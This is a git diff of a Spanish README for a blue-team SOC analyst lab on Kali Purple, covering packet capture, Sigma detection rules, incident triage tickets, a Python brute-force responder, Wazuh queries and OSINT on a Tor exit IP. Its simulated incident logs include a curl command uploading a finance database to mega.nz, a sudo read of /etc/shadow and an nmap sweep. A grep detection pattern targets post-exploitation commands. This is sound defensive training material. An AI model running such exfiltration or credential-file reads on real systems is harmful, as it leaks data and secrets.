@@ -1,41 +1,48 @@
-![](./img/banner_kali.jpg)
-
-# Kali-Purple-SOC-Ops - Suite Defensiva SOC L1
-
-Este repositorio es la continuación operativa de [![Linux-SOC-Labs](https://img.shields.io/badge/Linux--SOC--Labs-c5a3ff?style=flat)](https://github.com/gutierrezsebasg/Linux-SOC-Labs). Aquí documento el despliegue y uso de la suite defensiva de **Kali Purple** orientado al rol de **SOC Analyst L1 / Blue Team**, enfocado en Detect, Protect y Respond.
-
 <p align="center">
-  <a href="#m1"><img src="https://img.shields.io/badge/M1-DESPLIEGUE-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m2"><img src="https://img.shields.io/badge/M2-TRÁFICO-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m3"><img src="https://img.shields.io/badge/M3-DETECCIÓN-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m4"><img src="https://img.shields.io/badge/M4-TRIAGE-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m5"><img src="https://img.shields.io/badge/M5-SOAR_AUTOMATIZACIÓN-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m6"><img src="https://img.shields.io/badge/M6-SIEM_CONSOLA-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m7"><img src="https://img.shields.io/badge/M7-THREAT_INTEL-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m8"><img src="https://img.shields.io/badge/M8-IPTABLES_SOAR-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m9"><img src="https://img.shields.io/badge/M9-FIRMAS_PROPIAS-c5a3ff?style=for-the-badge" /></a>
-  <a href="#m10"><img src="https://img.shields.io/badge/M10-CONSOLIDACIÓN-c5a3ff?style=for-the-badge" /></a>
+  <img src="./assets/header.svg" alt="Kali-Purple-SOC-Ops - Suite Defensiva SOC L1" width="100%" />
 </p>
 
 <p align="center">
-  <img src="https://img.shields.io/badge/Kali_Purple-557C94?style=flat&logo=kalilinux&logoColor=white" />
-  <img src="https://img.shields.io/badge/Python-3776AB?style=flat&logo=python&logoColor=white" />
-  <img src="https://img.shields.io/badge/Bash-4EAA25?style=flat&logo=gnubash&logoColor=white" />
-  <img src="https://img.shields.io/badge/SOC_L1-Defend_Monitor_Respond-c5a3ff" />
+  <img src="./assets/divider-text.svg" alt="" width="100%" />
 </p>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/573bb79d-ea66-44ed-a584-19021d21e696" />
+Continuación operativa de [**Linux-SOC-Labs**](https://github.com/gutierrezsebasg/Linux-SOC-Labs). Documenta el despliegue y operación de la suite defensiva de **Kali Purple** bajo el ciclo **Detect, Protect y Respond** (NIST SP 800-61), con trazabilidad completa del incidente **`INC-2026-1023-01`** desde su escenario SIEM hasta el enriquecimiento OSINT, la contención automatizada y la ingeniería de reglas custom.
+
+**Entorno y herramientas:** `Kali Purple` · `Python` · `Bash` · `Tshark` · `tcpdump` · `Sigma` · `Wazuh SIEM` · `Suricata IDS` · `iptables` · `UFW`
+
+<p align="center">
+  <img src="./assets/divider.svg" alt="" width="100%" />
+</p>
+
+### Índice de módulos
+
+| Módulo | Contenido | Modalidad |
+| :--- | :--- | :--- |
+| [**M1**](#m1) | Despliegue, auditoría de binarios y verificación de captura en vivo | `Práctica` |
+| [**M2**](#m2) | Captura y análisis de tráfico HTTP en claro (`tcpdump` / `.pcap`) | `Práctica` |
+| [**M3**](#m3) | Traducción de regla `Sigma` a `grep` en entorno virtual `venv` | `Práctica` |
+| [**M4**](#m4) | Gestión, triaje VP/FP y documentación de 3 tickets L1 | `Tabletop` |
+| [**M5**](#m5) | Playbook IR-01 (NIST) y automatización SOAR L1 en Python | `Práctica` |
+| [**M6**](#m6) | Escenario SIEM Wazuh (DQL/Lucene) y ticket `INC-2026-1023-01` | `Tabletop` |
+| [**M7**](#m7) | Threat Intelligence y enriquecimiento OSINT (`185.220.101.5`) | `Práctica` |
+| [**M8**](#m8) | Contención automatizada con Python + `iptables` (`containment.py`) | `Práctica` |
+| [**M9**](#m9) | Ingeniería de detección: firmas custom en `Suricata` y `Wazuh` | `Práctica` |
+| [**M10**](#m10) | Consolidación, arquitectura integrada y matriz global NIST | `Cierre` |
+
+<p align="center">
+  <img src="./assets/divider.svg" alt="" width="100%" />
+</p>
 
 <a id="m1"></a>
-## Módulo 1: Despliegue, Auditoría y Verificación del Entorno [Completado]
+### `M01` · Despliegue, Auditoría y Verificación del Entorno · `Práctica`
 
 <details open>
-<summary><b>Objetivo: Dejé mi estación L1 operativa - audité 3 herramientas y validé captura en vivo</b></summary>
+<summary><b>Estación L1 operativa: auditoría de 3 herramientas defensivas y captura en vivo validada</b></summary>
 
-### Descripción General
-Auditoría de la suite defensiva nativa de **Kali Purple**. Resolución de dependencias faltantes y validación de captura en vivo para habilitar operaciones SOC L1.
+#### Descripción
+Auditoría de la suite defensiva nativa de **Kali Purple**, resolución de dependencias faltantes (`ufw`) y validación de captura en vivo para habilitar operaciones SOC L1.
 
-### Comandos y Herramientas Utilizadas
+#### Comandos utilizados
 ```bash
 # 1. Verificación de binarios defensivos nativos
 which tshark tcpdump ufw
@@ -47,43 +54,40 @@ sudo apt update && sudo apt install ufw -y
 sudo tshark -i any -c 10
 ```
 
-### Matriz de Herramientas Auditadas
+#### Matriz de herramientas auditadas
 | Herramienta | NIST | Estado | Uso en SOC L1 |
 | :--- | :---: | :---: | :--- |
-| **Tshark** | Detect | ![Verificado](https://img.shields.io/badge/Verificado-c5a3ff) | Inspección y filtrado de tráfico `.pcap` |
-| **Tcpdump** | Detect | ![Verificado](https://img.shields.io/badge/Verificado-c5a3ff) | Captura rápida en interfaces |
-| **UFW** | Protect | ![Instalado](https://img.shields.io/badge/Instalado-c5a3ff) | Contención por reglas de firewall |
+| **Tshark** | Detect | `Verificado` | Inspección y filtrado de tráfico `.pcap` |
+| **Tcpdump** | Detect | `Verificado` | Captura rápida en interfaces |
+| **UFW** | Protect | `Instalado` | Contención por reglas de firewall |
 
-### Evidencia de Análisis
+#### Evidencia de análisis
 <p align="center">
   <img src="./img/tshark-evidencia.jpg" width="85%" alt="Evidencia Tshark 10 paquetes" />
 </p>
 
 > **Validación:** Captura de 10 paquetes con `tshark -i any -c 10`. Timestamp correcto, IP origen `10.0.2.15`, resolución DNS hacia `8.8.8.8` y tráfico TCP `443`. Estación L1 operativa.
 
-### Resultado
-**Estación Kali Purple L1 operativa.** Binarios de Detect (`tshark`, `tcpdump`) y Protect (`ufw`) verificados y captura en vivo validada. Lista para Módulo 2.
-
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/fbe1f186-6bec-4ced-80c7-68825271e047" />
+---
 
 <a id="m2"></a>
-## Módulo 2: Análisis de Tráfico de Red [Completado]
+### `M02` · Análisis de Tráfico de Red · `Práctica`
 
 <details>
-<summary><b>Objetivo: Dejé mi captura lista - capturé 13 paquetes HTTP y validé User-Agent en claro</b></summary>
+<summary><b>Captura lista: 13 paquetes HTTP en <code>.pcap</code> y validación de <code>User-Agent</code> en texto claro</b></summary>
 
-### Descripción General
-Captura y análisis de tráfico HTTP con `tcpdump` para trazar una petición web completa y validar la exposición de `User-Agent` en texto claro. Generación de `.pcap` como evidencia forense L1.
+#### Descripción
+Captura y análisis de tráfico HTTP con `tcpdump` para trazar una petición web completa y validar la exposición de `User-Agent` en texto claro, generando un `.pcap` como evidencia forense L1.
 
-### Comandos y Herramientas Utilizadas
+#### Comandos utilizados
 ```bash
 # 1. Captura y guardado de tráfico HTTP
 sudo tcpdump -i eth0 -w captura_modulo2.pcap 'tcp port 80'
 
 # 2. Generación de petición con User-Agent personalizado (segunda pestaña)
-curl -A "Nikto-Test-SOC" http://httpbin.org/get
+curl -A "Nikto-Test-SOC" [http://httpbin.org/get](http://httpbin.org/get)
 
 # 3. Lectura y validación del .pcap
 tcpdump -nn -r captura_modulo2.pcap
@@ -95,38 +99,35 @@ tcpdump -nn -r captura_modulo2.pcap 'tcp port 80 and (((ip[2:2] - ((ip[0]&0xf)<<
 tcpdump -A -nn -r captura_modulo2.pcap 'tcp port 80'
 ```
 
-### Secuencia de Paquetes y Trazabilidad
-| Evento / Paquete | Flags | Descripción Técnica |
+#### Secuencia de paquetes y trazabilidad
+| Evento / Paquete | Flags | Descripción técnica |
 | :--- | :---: | :--- |
 | **Inicio de sesión** | `[S]`, `[S.]`, `[.]` | Handshake completo SYN / SYN-ACK / ACK |
 | **Petición HTTP** | `[P.]` | Envío `GET` con `User-Agent: Nikto-Test-SOC` en claro |
 | **Respuesta** | `[P.] 200 OK` | Servidor responde JSON |
 | **Cierre** | `[F.]`, `[.]` | Terminación ordenada TCP |
 
-### Evidencia de Análisis
+#### Evidencia de análisis
 <p align="center">
   <img src="./img/tcpdump.evidencia.jpg" width="85%" alt="Evidencia tcpdump 13 paquetes" />
 </p>
 
 > **Validación:** Archivo `captura_modulo2.pcap` con 13 paquetes validados. Flujo completo capturado y cabecera `Nikto-Test-SOC` verificada con flag `-A` en texto plano.
 
-### Resultado
-**Tráfico HTTP capturado y validado.** Ajusté la interfaz y usé `-A` para verificar el `User-Agent` en texto claro. Se generó, guardó e inspeccionó el `.pcap` con 13 paquetes como evidencia L1.
-
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/9740adf3-842e-490e-a636-3f2a67bb7677" />
+---
 
 <a id="m3"></a>
-## Módulo 3: Análisis de Amenazas, Logs & Reglas Defensivas [Completado]
+### `M03` · Análisis de Amenazas, Logs y Reglas Defensivas · `Práctica`
 
 <details>
-<summary><b>Objetivo: Lab de detección listo - traduje 1 regla Sigma a grep y validé 3 comandos de post-explotación</b></summary>
+<summary><b>Lab de detección listo: regla <code>Sigma</code> traducida a <code>grep</code> validando 3 comandos de post-explotación</b></summary>
 
-### Descripción General
-Creación y traducción de reglas de detección con **Sigma** para estandarizar lógica de detección independiente del SIEM. Resolución de dependencias descontinuadas de `sigmatools` (predecesor de `sigma-cli`) aislando el entorno con `venv` y validación del patrón en consola.
+#### Descripción
+Creación y traducción de reglas de detección con **Sigma** para estandarizar lógica agnóstica de SIEM. Resolución de dependencias legacy de `sigmatools` (predecesor de `sigma-cli`) aislando el entorno con `venv` y validación del patrón sobre logs en consola.
 
-### Comandos y Herramientas Utilizadas
+#### Comandos utilizados
 ```bash
 # 1. Configuración de entorno aislado para sigmatools
 python3 -m venv venv
@@ -143,107 +144,73 @@ echo -e "usuario ejecutando cat /etc/passwd\noperacion normal\nuname -a ejecutad
 grep -P -i '^(?:.*.*cat /etc/passwd.*|.*.*uname -a.*|.*.*id.*)' tus_logs.txt
 ```
 
-### Regla y Patrón Generado
+#### Regla y patrón generado
 | Fase | Artefacto | Detalle |
 | :--- | :--- | :--- |
 | **Regla origen** | `regla_prueba.yml` | Detección de enumeración/post-explotación (`cat /etc/passwd`, `uname -a`, `id`) |
 | **Traducción** | `sigmac -t grep` | Conversión a regex ejecutable en terminal |
 | **Patrón final** | `grep -P -i` | `^(?:.*.*cat /etc/passwd.*\|.*.*uname -a.*\|.*.*id.*)` |
 
-### Matriz de Herramientas Auditadas
-| Herramienta | NIST | Estado | Uso en SOC L1 |
-| :--- | :---: | :---: | :--- |
-| **Sigma / Sigmac** | Detect | <img src="https://img.shields.io/badge/Traducido-c5a3ff" /> | Estandarización de reglas agnósticas de SIEM |
-| **Python venv** | N/A | <img src="https://img.shields.io/badge/Aislado-c5a3ff" /> | Aislamiento de dependencias legacy |
-| **Grep -P** | Detect | <img src="https://img.shields.io/badge/Validado-c5a3ff" /> | Validación de detección sobre logs |
-
-### Evidencia de Análisis
+#### Evidencia de análisis
 <p align="center">
   <img src="./img/evidencia-sigma.jpg" width="85%" alt="Evidencia Sigma a grep" />
 </p>
 
-> **Validación:** Entorno virtual activo, conversión exitosa de `regla_prueba.yml` a patrón grep y filtrado correcto de 2 líneas maliciosas sobre `tus_logs.txt`.
-
-### Resultado
-**Regla defensiva operativa en terminal.** Aislé dependencias con `venv` y validé la lógica de detección directamente sobre logs de prueba.
+> **Validación:** Entorno virtual activo, conversión exitosa de `regla_prueba.yml` a patrón `grep` y detección exacta de las 2 líneas maliciosas sobre `tus_logs.txt`.
 
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/bcb8a8c8-5fa7-4c7d-bed7-eba8e3ec3e3d" />
+---
 
 <a id="m4"></a>
-## Módulo 4: Gestión, Triage y Documentación de Incidentes SOC L1 [Ejercicio Simulado]
+### `M04` · Gestión, Triaje y Documentación de Incidentes L1 · `Tabletop`
 
 <details>
-<summary><b>Objetivo: Triage L1 documentado - clasifiqué 3 alertas simuladas (2 VP y 1 FP) con criterio de escalamiento a L2</b></summary>
+<summary><b>Triaje L1 documentado: 3 alertas simuladas clasificadas (2 VP y 1 FP) con criterio de escalamiento a L2</b></summary>
 
-### Descripción General
-Ejercicio *tabletop* de triaje y documentación de 3 alertas simuladas como analista L1: diferenciación entre verdadero positivo (VP) y falso positivo (FP), contención inicial y criterio de escalamiento a L2 ante exfiltración confirmada.
-
-### Matriz de Incidentes (Resumen Ejecutivo)
+#### Resumen ejecutivo
 | Ticket | Severidad | Clasificación | Estado | Acción L1 |
 | :--- | :---: | :---: | :---: | :--- |
-| **SOC-INC-2026-001** | Crítica | <img src="https://img.shields.io/badge/VP_Verdadero_Positivo-ff6b6b" /> | <img src="https://img.shields.io/badge/Cerrado-c5a3ff" /> | Bloqueo de cuenta |
-| **SOC-INC-2026-002** | Crítica | <img src="https://img.shields.io/badge/VP_Exfiltracion-ff6b6b" /> | <img src="https://img.shields.io/badge/Escalado_L2-ffa500" /> | Aislamiento + Escalamiento |
-| **SOC-INC-2026-003** | Baja | <img src="https://img.shields.io/badge/FP_Legitimo-4caf50" /> | <img src="https://img.shields.io/badge/Cerrado-c5a3ff" /> | Cierre sin contención |
+| **SOC-INC-2026-001** | Crítica | `VP · Verdadero Positivo` | `Cerrado` | Bloqueo de cuenta |
+| **SOC-INC-2026-002** | Crítica | `VP · Exfiltración` | `Escalado L2` | Aislamiento + Escalamiento |
+| **SOC-INC-2026-003** | Baja | `FP · Legítimo` | `Cerrado` | Cierre sin contención |
 
-### Ticket #1: Acceso No Autorizado a Archivos Críticos
-**ID:** `SOC-INC-2026-001` | **Fecha:** `2026-10-18T20:15:00Z` | **Host:** `SOC-PC-01`
+#### Ticket #1 · Acceso no autorizado a archivos críticos
+**ID:** `SOC-INC-2026-001` · **Fecha:** `2026-10-18T20:15:00Z` · **Host:** `SOC-PC-01`
 
-**Resumen:** Usuario `invitado_01` sin privilegios intentó leer `/etc/shadow` vía `sudo cat`. Archivo con hashes de contraseñas; marcado como crítico.
-
-**Evidencia (Log del escenario):**
+Usuario `invitado_01` sin privilegios intentó leer `/etc/shadow` vía `sudo cat`.
 ```text
 2026-10-18T20:15:00Z SOC-PC-01 sudo: invitado_01 : TTY=pts/1 ; PWD=/home/invitado_01 ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
 ```
+* **Acción L1:** Bloqueo inmediato de `invitado_01`, revisión de `/etc/sudoers` y notificación a sysadmin.
 
-**Acción L1:**
-1. Bloqueo inmediato de `invitado_01`
-2. Revisión de `/etc/sudoers` por posible mala configuración
-3. Notificación a sysadmin
+#### Ticket #2 · Detección y exfiltración de datos (Escalamiento a L2)
+**ID:** `SOC-INC-2026-002` · **Fecha:** `2026-10-18T03:30:00Z` · **Host:** `SOC-FINANCE-01`
 
-### Ticket #2: Detección y Exfiltración de Datos (Escalamiento a L2)
-**ID:** `SOC-INC-2026-002` | **Fecha:** `2026-10-18T03:30:00Z` | **Host:** `SOC-FINANCE-01`
-
-**Resumen:** Actividad fuera de horario. Cuenta `admin_maint` ejecuta escaneo `nmap -sS -p 1-65535 192.168.1.0/24` y exfiltra `db_finance.zip` hacia `mega.nz` con `curl`.
-
-**Evidencia (Log del escenario):**
+Actividad fuera de horario: `admin_maint` ejecuta escaneo `nmap` completo y exfiltra `db_finance.zip` hacia `mega.nz` con `curl`.
 ```text
 2026-10-18T03:30:12Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=nmap -sS -p 1-65535 192.168.1.0/24
-2026-10-18T03:32:45Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=curl -F "file=@/var/backups/db_finance.zip" https://mega.nz/upload
+2026-10-18T03:32:45Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=curl -F "file=@/var/backups/db_finance.zip" [https://mega.nz/upload](https://mega.nz/upload)
 ```
+* **Acción L1 → L2:** Aislamiento de red de `SOC-FINANCE-01` para cortar la exfiltración y escalamiento inmediato a L2/IR por exfiltración confirmada y posible movimiento lateral.
 
-**Acción L1 -> L2:**
-1. **Contención L1:** Aislamiento de red de `SOC-FINANCE-01` para cortar la exfiltración
-2. **Escalamiento:** Traspaso a L2/IR por exfiltración confirmada y posible movimiento lateral
+#### Ticket #3 · Script de mantenimiento legítimo (Falso Positivo)
+**ID:** `SOC-INC-2026-003` · **Fecha:** `2026-10-18T14:15:00Z` · **Severidad:** Baja
 
-### Ticket #3: Script de Mantenimiento Legítimo (Falso Positivo)
-**ID:** `SOC-INC-2026-003` | **Fecha:** `2026-10-18T14:15:00Z` | **Severidad:** Baja
-
-**Resumen:** Alerta por `actualizar_firmas.ps1` en equipo de marketing. Validado con TI como despliegue autorizado.
-
-**Acción y Cierre:**
-- Validado en canal oficial `#it-ops` con ticket de cambio `CR-8492`
-- Cierre como FP sin contención
-
-### Resultado
-**Triage L1 completado.** 3 incidentes documentados con evidencia, contención y criterio de escalamiento (2 VP cerrados/escalados y 1 FP validado).
+Alerta por `actualizar_firmas.ps1` en equipo de marketing, validada en `#it-ops` contra el ticket de cambio autorizado `CR-8492`. Cierre como FP sin contención.
 
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/dfddb146-af31-4d48-b567-4fd047532b57" />
+---
 
 <a id="m5"></a>
-## Módulo 5: Playbooks de Respuesta a Incidentes y Automatización con Python (SOAR L1) [Completado]
+### `M05` · Playbooks de Respuesta y Automatización SOAR L1 en Python · `Práctica`
 
 <details>
-<summary><b>Objetivo: Playbook SOAR listo - documenté IR-01 bajo NIST y automaticé detección de brute force SSH en Python</b></summary>
+<summary><b>Playbook IR-01 bajo NIST SP 800-61 y script <code>soar_l1_responder.py</code> para fuerza bruta SSH</b></summary>
 
-### Descripción General
-Integración del marco de respuesta a incidentes **NIST SP 800-61** con automatización práctica en Python para tareas de SOC L1: playbook estandarizado + script que parsea logs, detecta el umbral y propone el comando de contención sin bloquear a ciegas en producción.
-
-### 1. Marco Teórico: Playbook IR-01 - Fuerza Bruta SSH
-**MITRE ATT&CK:** `T1110 - Brute Force` | **NIST:** Respond
+#### 1. Playbook IR-01 · Fuerza Bruta SSH
+**MITRE ATT&CK:** `T1110 - Brute Force` · **NIST:** `Respond`
 
 | Fase NIST | Acción L1 | Herramienta |
 | :--- | :--- | :--- |
@@ -253,17 +220,9 @@ Integración del marco de respuesta a incidentes **NIST SP 800-61** con automati
 | **Erradicación** | Auditoría de logins exitosos desde IP maliciosa | `auth.log`, `lastlog` |
 | **Post-Incidente** | Ticket + actualización de blocklist | Documentación |
 
-### 2. Automatización SOC L1 con Python
-Script que analiza logs, extrae IPs mediante regex, evalúa un umbral de laboratorio (`UMBRAL_ALERTA = 3`; ajustable a 5–10+ en producción) y sugiere el comando de mitigación para validación humana L1.
+#### 2. Automatización en Python (`soar_l1_responder.py`)
+Parsea logs mediante regex, evalúa umbral de laboratorio (`UMBRAL_ALERTA = 3`; ajustable a 5–10+ en producción) y propone el comando de mitigación para validación humana L1.
 
-**Log de prueba (`prueba_log.txt`):**
-```text
-Oct 18 20:15:01 SOC-PC-01 sshd[1234]: Failed password for root from 192.168.1.105 port 22
-Oct 18 20:15:03 SOC-PC-01 sshd[1234]: Failed password for root from 192.168.1.105 port 22
-Oct 18 20:15:05 SOC-PC-01 sshd[1234]: Failed password for root from 192.168.1.105 port 22
-```
-
-**Código (`soar_l1_responder.py`):**
 ```python
 #!/usr/bin/env python3
 import re
@@ -296,46 +255,27 @@ if __name__ == "__main__":
     analizar_logs()
 ```
 
-### Matriz de Herramientas Auditadas
-| Herramienta | NIST | Estado | Uso en SOC L1 |
-| :--- | :---: | :---: | :--- |
-| **Python + Regex** | Detect | <img src="https://img.shields.io/badge/Automatizado-c5a3ff" /> | Extracción y conteo de IPs atacantes |
-| **UFW** | Contain | <img src="https://img.shields.io/badge/Propuesta-c5a3ff" /> | Sugerencia de contención L1 |
-| **Playbook IR-01** | Respond | <img src="https://img.shields.io/badge/Documentado-c5a3ff" /> | Procedimiento estándar NIST |
-
-### Evidencia de Análisis
+#### Evidencia de análisis
 <p align="center">
   <img src="./img/evidencia-python.png" width="85%" alt="Evidencia SOAR L1 Python" />
 </p>
 
-> **Validación:** Script ejecutado sobre `prueba_log.txt`. Detección de `192.168.1.105` con 3 intentos fallidos y generación automática de la propuesta `ufw deny`.
-
-### Resultado
-**Playbook IR-01 documentado y automatizado.** Paso de búsqueda manual en logs a análisis automatizado en Python con criterio de validación L1.
+> **Validación:** Ejecutado sobre `prueba_log.txt`, detectando `192.168.1.105` (3 intentos fallidos) y generando automáticamente la propuesta `ufw deny`.
 
 </details>
 
-<img width="800" height="4" alt="imagen" src="https://github.com/user-attachments/assets/8fdeffe5-92cb-4ef1-a331-e62068dfcc83" />
+---
 
 <a id="m6"></a>
-## Módulo 6: Escenario SIEM y Gestión de Operaciones SOC [Simulación Tabletop]
+### `M06` · Escenario SIEM (Wazuh) y Gestión de Operaciones · `Tabletop`
 
 <details>
-<summary><b>Objetivo: Escenario SIEM documentado - definí queries DQL/Lucene de Wazuh para fuerza bruta SSH y documenté INC-2026-1023-01 como VP escalado a L2</b></summary>
+<summary><b>Queries DQL/Lucene de Wazuh para fuerza bruta SSH y documentación del ticket <code>INC-2026-1023-01</code></b></summary>
 
-### Descripción General
-Escenario *tabletop* de operación sobre consola **Wazuh SIEM**, pasando del análisis manual en `/var/log/auth.log` a consultas estructuradas con **DQL / Lucene** sobre campos normalizados (`rule.id`, `rule.groups`, `rule.level`, `data.srcip`). Este incidente (`INC-2026-1023-01`) sirve de hilo conductor real para el enriquecimiento OSINT en M7, la contención en M8 y la ingeniería de reglas en M9.
+#### Descripción
+Escenario *tabletop* sobre **Wazuh SIEM** traduciendo búsquedas manuales a consultas estructuradas **DQL / Lucene** (`rule.id`, `rule.groups`, `rule.level`, `data.srcip`). Este incidente sirve de hilo conductor para el enriquecimiento real en M7, contención en M8 y reglas custom en M9.
 
-### 1. Flujo Conceptual Aplicado al Escenario SIEM
-| Concepto | Aplicación en el Escenario L1 |
-| :--- | :--- |
-| **Ingesta** | Recolección centralizada de `auth.log` y eventos IDS (Suricata) |
-| **Normalización** | Mapeo de log crudo a campos `data.srcip`, `rule.id`, `data.dstuser`, `rule.level` |
-| **Correlación** | Agrupación de 24 fallos en 30 segundos seguidos de un acceso exitoso |
-| **Enriquecimiento** | Validación externa del IoC (`185.220.101.5`) por CLI y AbuseIPDB (ejecutado en M7) |
-| **Triaje** | Clasificación como Verdadero Positivo al confirmarse autenticación exitosa |
-
-### 2. Búsqueda y Caza de Amenazas (DQL / Lucene en Wazuh Dashboard)
+#### Consultas DQL / Lucene en Wazuh Dashboard
 ```text
 # 1. Fuerza bruta SSH detectada por reglas nativas de Wazuh (5712 / 5763)
 rule.id: (5712 OR 5763)
@@ -344,127 +284,76 @@ rule.id: (5712 OR 5763)
 rule.groups: "sshd" AND data.srcip: "185.220.101.5" AND (rule.level >= 8 OR rule.id: 5715)
 ```
 
-### 3. Ticket de Incidente: INC-2026-1023-01
-
+#### Ticket de Incidente · `INC-2026-1023-01`
 | Campo | Detalle |
 | :--- | :--- |
-| **ID** | `INC-2026-1023-01` |
-| **Estado** | ![Escalado L2](https://img.shields.io/badge/Escalado_L2-ffa500) |
-| **Analista** | `@gutierrezsebasg` - SOC L1 |
-| **Fecha** | `2026-10-23` |
-| **Severidad** | ![ALTA Nivel 10](https://img.shields.io/badge/ALTA_Nivel_10-ff6b6b) |
+| **ID / Fecha** | `INC-2026-1023-01` · `2026-10-23` |
+| **Analista / Estado** | `@gutierrezsebasg` (SOC L1) · `Escalado L2` |
+| **Severidad / Veredicto** | `ALTA (Nivel 10)` · `VP · Verdadero Positivo` |
+| **Reglas Wazuh** | `5712 / 5763` (SSHD brute force) + `5715` (SSHD authentication success) |
+| **Activo / Usuario** | `srv-db-prod-01` (`192.168.10.50`) · `root` |
+| **IP Origen (IoC)** | `185.220.101.5` (Tor Exit Node validado en M7) |
 
-**A. Resumen de la Alerta**
-- **Reglas Wazuh:** `5712 / 5763` (SSHD brute force, nivel 10) correlacionada con `5715` (SSHD authentication success)
-- **IP Origen:** `185.220.101.5` (Externa - validada como Tor Exit Node en M7)
-- **Host Afectado:** `srv-db-prod-01` (`192.168.10.50`)
-- **Usuario Impactado:** `root`
-
-**B. Hallazgos del Triaje**
+**Hallazgos del triaje:**
 ```text
 2026-10-23T... srv-db-prod-01 sshd: 24 intentos fallidos en 30s desde 185.220.101.5 (Rule 5712/5763)
 2026-10-23T... srv-db-prod-01 sshd: Accepted password for root from 185.220.101.5 (Rule 5715)
 OSINT (M7): 185.220.101.5 reportada con 100% de abuso en AbuseIPDB - Tor Exit Node
 ```
-> La correlación entre 24 intentos fallidos y un evento `Accepted password` para `root` confirma el compromiso de la cuenta.
 
-**C. Acciones de Contención Ejecutadas / Propuestas**
-1. Bloqueo prioritario de la IP en firewall (automatizado y validado en M8)
-2. Cierre preventivo de sesión activa de `root` y rotación de credenciales
-3. Escalamiento inmediato a L2/IR para análisis forense de `srv-db-prod-01`
-
-**D. Veredicto y Clasificación**
-- **Clasificación:** ![VP Verdadero Positivo](https://img.shields.io/badge/VP_Verdadero_Positivo-ff6b6b) - Incident
-- **Causa Raíz:** Acceso `root` por contraseña expuesto a fuerza bruta SSH sin bloqueo automático ni autenticación por llaves.
-
-### Matriz de Conceptos y Herramientas del Escenario
-| Herramienta / Concepto | NIST | Modalidad | Uso en SOC L1 |
-| :--- | :---: | :---: | :--- |
-| **Wazuh SIEM (Reglas 5712/5763/5715)** | Detect | ![Tabletop](https://img.shields.io/badge/Tabletop-c5a3ff) | Correlación de fuerza bruta y login exitoso SSH |
-| **DQL / Lucene** | Detect | ![Documentado](https://img.shields.io/badge/Documentado-c5a3ff) | Filtrado por `rule.id`, `rule.groups` y `data.srcip` |
-| **AbuseIPDB / OSINT** | Respond | ![Ejecutado_M7](https://img.shields.io/badge/Ejecutado_M7-c5a3ff) | Enriquecimiento real del IoC en Módulo 7 |
-
-### Resultado
-**Escenario SIEM y ticket L1 documentados.** `INC-2026-1023-01` queda estructurado con reglas reales de Wazuh y listo para su validación OSINT real en M7, contención real en M8 y reglas custom en M9.
+* **Contención y escalamiento:** Bloqueo prioritario de la IP en firewall (ejecutado en M8), cierre de sesión activa de `root`, rotación de credenciales y escalamiento inmediato a L2/IR para análisis forense del servidor.
+* **Causa raíz:** Acceso `root` por contraseña expuesto a fuerza bruta SSH sin bloqueo automático ni autenticación por llaves.
 
 </details>
 
-<img width="800" height="4" alt="linea morada" src="https://github.com/user-attachments/assets/8fdeffe5-92cb-4ef1-a331-e62068dfcc83" />
+---
 
 <a id="m7"></a>
-## Módulo 7: Threat Intelligence y Enriquecimiento OSINT [Completado]
+### `M07` · Threat Intelligence y Enriquecimiento OSINT · `Práctica`
 
 <details>
-<summary><b>Objetivo: Enriquecimiento OSINT ejecutado - investigué 185.220.101.5 por CLI y validé 100% de abuso en AbuseIPDB</b></summary>
+<summary><b>Enriquecimiento ejecutado: investigación de <code>185.220.101.5</code> por CLI y validación en AbuseIPDB (100% abuso)</b></summary>
 
-### Descripción General
-Investigación real por CLI y fuentes abiertas del IoC `185.220.101.5` proveniente del escenario `INC-2026-1023-01` (M6). Validación de resolución inversa, ISP y reputación global antes de aplicar contención permanente.
+#### Descripción
+Investigación real por CLI y fuentes abiertas del IoC `185.220.101.5` vinculado al ticket `INC-2026-1023-01` (M6) para validar resolución inversa, organización y reputación antes de contener.
 
-### 1. Análisis de IoC
-| Indicador | Detalle |
-| :--- | :--- |
-| **IP Analizada** | `185.220.101.5` |
-| **Contexto** | Fuerza bruta SSH - Reglas Wazuh `5712 / 5763` (24 intentos en 30s) |
-| **Origen ticket** | `INC-2026-1023-01` - `srv-db-prod-01` |
-
-### 2. Comandos y Herramientas Utilizadas
+#### Comandos utilizados
 ```bash
 # 1. Resolución DNS inversa por CLI
 dig -x 185.220.101.5 +short
 
 # 2. Validación de organización / ISP
 whois 185.220.101.5 | grep -i org
-
-# 3. Consulta OSINT
-# Verificación de reputación en AbuseIPDB (IP Checker)
 ```
 
-### Desglose de Hallazgos Técnicos
+#### Hallazgos técnicos
 | Fuente | Resultado | Qué confirma |
 | :--- | :--- | :--- |
-| **dig -x** | `berlin01.tor-exit.artikel10.org.` | Tráfico originado en un nodo de salida Tor |
-| **AbuseIPDB** | Confidence 100% - 5.778 reportes | Historial masivo y activo de abuso |
-| **WHOIS / ISP** | `Artikel10 e.V. - Alemania` | Organización conocida por operar nodos Tor |
+| **`dig -x`** | `berlin01.tor-exit.artikel10.org.` | Tráfico originado en un nodo de salida Tor |
+| **AbuseIPDB** | Confidence 100% · 5.778 reportes | Historial masivo y activo de abuso |
+| **WHOIS / ISP** | `Artikel10 e.V. - Alemania` | Organización operadora de nodos Tor |
 
-### Matriz de Herramientas Auditadas
-| Herramienta | NIST | Estado | Uso en SOC L1 |
-| :--- | :---: | :---: | :--- |
-| **dig** | Detect | ![Validado](https://img.shields.io/badge/Validado-c5a3ff) | Resolución inversa del IoC desde consola |
